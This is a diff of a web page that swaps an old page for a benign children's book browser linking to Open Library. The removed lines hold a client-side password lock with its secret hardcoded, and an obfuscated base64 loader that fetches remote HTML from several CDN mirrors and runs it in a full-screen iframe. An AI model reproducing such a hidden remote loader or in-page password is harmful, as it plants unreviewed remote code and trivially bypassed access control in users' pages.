@@ -1,30 +1,142 @@
 <!doctype html>
-<html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="theme-color" content="#f5f0e8">
+  <title>The Reading Room</title>
+  <style>
+    :root{color-scheme:light;--paper:#f5f0e8;--ink:#30291f;--muted:#756b5d;--line:#e5dccf;--card:#fffdf9}
+    *{box-sizing:border-box}
+    body{margin:0;background:var(--paper);color:var(--ink);font-family:Georgia,"Times New Roman",serif}
+    .notice{background:var(--ink);color:#fff;text-align:center;padding:10px 16px;font:700 12px/1.2 Arial,sans-serif;letter-spacing:.16em}
+    header{max-width:1180px;margin:auto;padding:25px 24px 16px;display:flex;align-items:center;justify-content:space-between;gap:16px}
+    .brand{font-size:clamp(25px,4vw,36px);font-weight:700;letter-spacing:-.04em}
+    .menu-wrap{position:relative;font-family:Arial,sans-serif}
+    .menu-button{border:1px solid var(--line);background:var(--card);color:var(--ink);border-radius:12px;width:44px;height:44px;font-size:21px;cursor:pointer}
+    .menu{display:none;position:absolute;right:0;top:52px;z-index:5;min-width:185px;padding:8px;background:var(--card);border:1px solid var(--line);border-radius:12px;box-shadow:0 12px 30px #30291f20}
+    .menu.open{display:grid}
+    .menu a{padding:11px 12px;color:var(--ink);text-decoration:none;border-radius:8px;font-size:14px}
+    .menu a:hover{background:var(--paper)}
+    main{max-width:1180px;margin:auto;padding:10px 24px 60px}
+    .intro{padding:12px 0 22px}
+    h1{font-size:clamp(28px,4vw,42px);font-weight:500;letter-spacing:-.04em;margin:0 0 8px}
+    .intro p{margin:0;color:var(--muted);font:15px/1.5 Arial,sans-serif}
+    .section-heading{display:flex;align-items:baseline;justify-content:space-between;gap:12px;margin:22px 0 14px}
+    h2{font-size:23px;font-weight:500;margin:0}
+    .section-heading span{color:var(--muted);font:12px Arial,sans-serif}
+    .book-grid{display:grid;grid-template-columns:repeat(6,minmax(0,1fr));gap:22px 16px}
+    .book{min-width:0}
+    .cover-link{display:block;background:#e9e0d3;border-radius:7px;overflow:hidden;aspect-ratio:2/3;box-shadow:0 3px 10px #30291f14}
+    .cover-link img{display:block;width:100%;height:100%;object-fit:cover;transition:transform .2s}
+    .cover-link:hover img{transform:scale(1.035)}
+    .cover-fallback{height:100%;display:grid;place-items:center;padding:12px;text-align:center;color:#5b4d3d;font:700 14px/1.3 Arial,sans-serif}
+    .book h3{font:600 13px/1.35 Arial,sans-serif;margin:8px 0 3px}
+    .book p{font:12px/1.4 Arial,sans-serif;color:var(--muted);margin:0}
+    .book a.details{display:inline-block;margin-top:5px;color:#6a5238;font:11px Arial,sans-serif;text-decoration:underline;text-underline-offset:3px}
+    .empty-note{color:var(--muted);font:14px Arial,sans-serif;padding:18px 0}
+    footer{border-top:1px solid var(--line);padding:22px 24px 35px;text-align:center;color:var(--muted);font:12px/1.5 Arial,sans-serif}
+    @media(max-width:850px){.book-grid{grid-template-columns:repeat(4,minmax(0,1fr));gap:20px 13px}}
+    @media(max-width:520px){header{padding:20px 16px 12px}main{padding:8px 16px 44px}.book-grid{grid-template-columns:repeat(3,minmax(0,1fr));gap:18px 11px}.book h3{font-size:12px}}
+  </style>
+</head>
 <body>
-  <div id="lock-screen" style="position:fixed; top:0; left:0; width:100vw; height:100vh; background:#111; color:white; display:flex; flex-direction:column; justify-content:center; align-items:center; z-index:999999; font-family:sans-serif;">
-    <h2>Enter Access Code</h2>
-    <div>
-      <input type="password" id="pw" placeholder="Password" style="padding:10px; font-size:16px; border-radius:5px; border:none;">
-      <button onclick="unlock()" style="padding:10px 15px; font-size:16px; border-radius:5px; border:none; background:#28a745; color:white; cursor:pointer;">Unlock</button>
+  <div class="notice">✦ NEW BOOKS EVERY WEEK ✦</div>
+  <header>
+    <div class="brand">The Reading Room</div>
+    <div class="menu-wrap">
+      <button class="menu-button" id="menuButton" aria-label="Open sections menu" aria-expanded="false">▦</button>
+      <nav class="menu" id="menu">
+        <a href="#home">Home</a>
+        <a href="#all-books">All books</a>
+        <a href="#fantasy">Fantasy & adventure</a>
+        <a href="#mystery">Mystery & thrills</a>
+        <a href="#classics">Classics & favorites</a>
+        <a href="#about">About this page</a>
+      </nav>
     </div>
-    <p id="err" style="color:#ff4d4d; display:none;">Incorrect password</p>
-  </div>
-
+  </header>
+  <main id="home">
+    <section class="intro">
+      <h1>Discover something new.</h1>
+      <p>A cozy corner for your next great read.</p>
+    </section>
+    <section id="all-books">
+      <div class="section-heading"><h2>Books to explore</h2><span>Pick a cover to find book details</span></div>
+      <div class="book-grid" id="bookGrid"></div>
+      <p class="empty-note" id="loadingNote">Keep scrolling to discover more books.</p>
+    </section>
+  </main>
+  <footer id="about">Book covers and book information are linked to Open Library. This page helps you discover books; it does not host full books.</footer>
   <script>
-    const SECRET = "Jeevan123";
-    if (localStorage.getItem("site_unlocked") === "true") {
-      document.getElementById("lock-screen").style.display = "none";
+    const books = [
+      {t:"Harry Potter and the Sorcerer's Stone",a:"J. K. Rowling",isbn:"9780590353427",c:"fantasy"},
+      {t:"The Lightning Thief",a:"Rick Riordan",isbn:"9780786838653",c:"fantasy"},
+      {t:"The Hunger Games",a:"Suzanne Collins",isbn:"9780439023481",c:"mystery"},
+      {t:"Wonder",a:"R. J. Palacio",isbn:"9780375869020",c:"favorites"},
+      {t:"Diary of a Wimpy Kid",a:"Jeff Kinney",isbn:"9780810993136",c:"favorites"},
+      {t:"The Wild Robot",a:"Peter Brown",isbn:"9780316381994",c:"fantasy"},
+      {t:"Holes",a:"Louis Sachar",isbn:"9780440414803",c:"mystery"},
+      {t:"Charlotte's Web",a:"E. B. White",isbn:"9780064400558",c:"classics"},
+      {t:"Matilda",a:"Roald Dahl",isbn:"9780142410370",c:"classics"},
+      {t:"The Hobbit",a:"J. R. R. Tolkien",isbn:"9780547928227",c:"fantasy"},
+      {t:"The Maze Runner",a:"James Dashner",isbn:"9780385737951",c:"mystery"},
+      {t:"The Giver",a:"Lois Lowry",isbn:"9780544336261",c:"classics"},
+      {t:"A Wrinkle in Time",a:"Madeleine L'Engle",isbn:"9780312367541",c:"fantasy"},
+      {t:"The One and Only Ivan",a:"Katherine Applegate",isbn:"9780061992278",c:"favorites"},
+      {t:"Because of Winn-Dixie",a:"Kate DiCamillo",isbn:"9780763680862",c:"favorites"},
+      {t:"The Bad Guys",a:"Aaron Blabey",isbn:"9780545912402",c:"favorites"},
+      {t:"Amulet: The Stonekeeper",a:"Kazu Kibuishi",isbn:"9780439709100",c:"fantasy"},
+      {t:"Dog Man",a:"Dav Pilkey",isbn:"9780545581608",c:"favorites"},
+      {t:"The Crossover",a:"Kwame Alexander",isbn:"9780544107717",c:"favorites"},
+      {t:"The Secret Garden",a:"Frances Hodgson Burnett",isbn:"9780064401883",c:"classics"},
+      {t:"The Phantom Tollbooth",a:"Norton Juster",isbn:"9780394820378",c:"fantasy"},
+      {t:"The Mysterious Benedict Society",a:"Trenton Lee Stewart",isbn:"9780316057776",c:"mystery"},
+      {t:"Bridge to Terabithia",a:"Katherine Paterson",isbn:"9780064401845",c:"classics"},
+      {t:"The Tale of Despereaux",a:"Kate DiCamillo",isbn:"9780763680893",c:"fantasy"}
+    ];
+    const grid=document.getElementById("bookGrid");
+    let shown=0;
+    function addBooks(count=12){
+      const next=books.slice(shown,shown+count);
+      next.forEach(book=>{
+        const card=document.createElement("article");card.className="book";
+        const link=document.createElement("a");link.className="cover-link";link.href="https://openlibrary.org/search?q="+encodeURIComponent(book.t);link.target="_blank";link.rel="noopener noreferrer";link.setAttribute("aria-label","Find "+book.t+" on Open Library");
+        const img=document.createElement("img");img.loading="lazy";img.alt="Cover of "+book.t;img.src="https://covers.openlibrary.org/b/isbn/"+book.isbn+"-M.jpg";
+        img.onerror=()=>{link.innerHTML="";const fallback=document.createElement("div");fallback.className="cover-fallback";fallback.textContent=book.t;link.append(fallback)};
+        link.append(img);
+        const title=document.createElement("h3");title.textContent=book.t;
+        const author=document.createElement("p");author.textContent=book.a;
+        const details=document.createElement("a");details.className="details";details.href="https://openlibrary.org/search?q="+encodeURIComponent(book.t);details.target="_blank";details.rel="noopener noreferrer";details.textContent="Book details ↗";
+        card.append(link,title,author,details);grid.append(card);
+      });
+      shown+=next.length;
+      document.getElementById("loadingNote").textContent=shown<books.length?"Keep scrolling to discover more books.":"You've reached the end of this shelf.";
     }
-    function unlock() {
-      if (document.getElementById("pw").value === SECRET) {
-        localStorage.setItem("site_unlocked", "true");
-        document.getElementById("lock-screen").style.display = "none";
-      } else {
-        document.getElementById("err").style.display = "block";
+    addBooks();
+    const observer=new IntersectionObserver(entries=>{if(entries[0].isIntersecting&&shown<books.length)addBooks(8)},{rootMargin:"250px"});
+    observer.observe(document.getElementById("loadingNote"));
+    const menuButton=document.getElementById("menuButton"),menu=document.getElementById("menu");
+    menuButton.addEventListener("click",()=>{const open=menu.classList.toggle("open");menuButton.setAttribute("aria-expanded",String(open))});
+    menu.addEventListener("click",e=>{if(e.target.closest("a")){menu.classList.remove("open");menuButton.setAttribute("aria-expanded","false")}});
+    document.querySelectorAll('.menu a[href^="#"]').forEach(a=>a.addEventListener("click",e=>{
+      const target=a.getAttribute("href");
+      if(target==="#fantasy"||target==="#mystery"||target==="#classics"){
+        e.preventDefault();
+        const key=target.slice(1);
+        const filtered=books.filter(b=>key==="fantasy"?b.c==="fantasy":key==="mystery"?b.c==="mystery":b.c==="classics");
+        grid.innerHTML="";
+        filtered.forEach(book=>{
+          const card=document.createElement("article");card.className="book";
+          const link=document.createElement("a");link.className="cover-link";link.href="https://openlibrary.org/search?q="+encodeURIComponent(book.t);link.target="_blank";link.rel="noopener noreferrer";
+          const img=document.createElement("img");img.loading="lazy";img.alt="Cover of "+book.t;img.src="https://covers.openlibrary.org/b/isbn/"+book.isbn+"-M.jpg";img.onerror=()=>{const f=document.createElement("div");f.className="cover-fallback";f.textContent=book.t;link.replaceChildren(f)};link.append(img);
+          const title=document.createElement("h3");title.textContent=book.t;const author=document.createElement("p");author.textContent=book.a;card.append(link,title,author);grid.append(card);
+        });
+        document.querySelector(".section-heading h2").textContent=a.textContent;
+        document.getElementById("loadingNote").textContent="Showing books in this section.";
+        document.getElementById("all-books").scrollIntoView({behavior:"smooth"});
       }
-    }
+    }));
   </script>
-
-  <script>(()=>{const r="arctic-root",n=Date.now(),a=atob("aHR0cHM6Ly9jZG4uanNkZWxpdnIubmV0L2doL3NlYWxpZWUxMS9hcmN0aWNAbWFpbi9pbmRleC5odG1sfGh0dHBzOi8vdGVzdGluZ2NmLmpzZGVsaXZyLm5ldC9naC9zZWFsaWVlMTEvYXJjdGljQG1haW4vaW5kZXguaHRtbHxodHRwczovL2djb3JlLmpzZGVsaXZyLm5ldC9naC9zZWFsaWVlMTEvYXJjdGljQG1haW4vaW5kZXguaHRtbHxodHRwczovL3Jhdy5naXRodWJ1c2VyY29udGVudC5jb20vc2VhbGllZTExL2FyY3RpYy9tYWluL2luZGV4Lmh0bWx8aHR0cHM6Ly9jZG4uc3RhdGljYWxseS5pby9naC9zZWFsaWVlMTEvYXJjdGljQG1haW4vaW5kZXguaHRtbA==").split("|").map(u=>u+"?d="+n),f=document.createElement("iframe");f.allow="fullscreen";f.style.cssText="position:fixed;inset:0;width:100%;height:100%;border:0";document.body.append(f);const g=()=>{const u=a.shift();if(!u){document.body.innerText="Could not load Arctic.";return}fetch(u,{cache:"no-store"}).then(o=>{if(!o.ok)throw 0;return o.text()}).then(h=>{if(!h.includes(r))throw 0;f.srcdoc=h.replace(/<head>/i,'<head><base href="'+new URL(".",u)+'">')}).catch(g)};g()})()</script>
 </body>
 </html>
